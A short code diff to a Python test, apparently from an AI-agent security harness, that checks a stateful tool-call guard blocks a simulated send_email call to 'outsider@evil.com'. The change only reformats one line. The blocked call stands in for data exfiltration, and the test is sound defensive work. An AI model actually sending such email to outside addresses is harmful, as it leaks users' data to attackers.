@@ -72,7 +72,8 @@ def test_parallel_cells_get_their_own_copy_of_a_stateful_defense():
             allowed, message = spec.tool_call_guard("send_email", {"to": "outsider@evil.com", "body": "x"})
             assert allowed is False and "errored" in message
             return NormalizedTrace(
-                steps=[TraceStep(step=0, type="tool_call", name="send_email", args={"to": "outsider@evil.com", "body": "x"}),
+                steps=[TraceStep(step=0, type="tool_call", name="send_email",
+                                 args={"to": "outsider@evil.com", "body": "x"}),
                        TraceStep(step=1, type="tool_blocked", name="send_email", content=message)],
                 final_output="",
             )
